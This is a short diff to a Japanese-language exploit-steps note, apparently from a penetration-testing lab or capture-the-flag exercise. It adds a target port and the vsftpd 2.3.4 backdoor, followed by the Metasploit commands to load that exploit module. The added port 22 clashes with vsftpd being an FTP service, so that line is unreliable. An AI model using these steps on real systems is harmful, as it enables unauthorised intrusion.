@@ -1,5 +1,8 @@
 ## Exploit手順
 
+対象ポート：22
+vsftpd 2.3.4   Backdoor Command Execution
+
 ```msfconsole```
 
 ```use exploit/unix/ftp/vsftpd_234_backdoor```
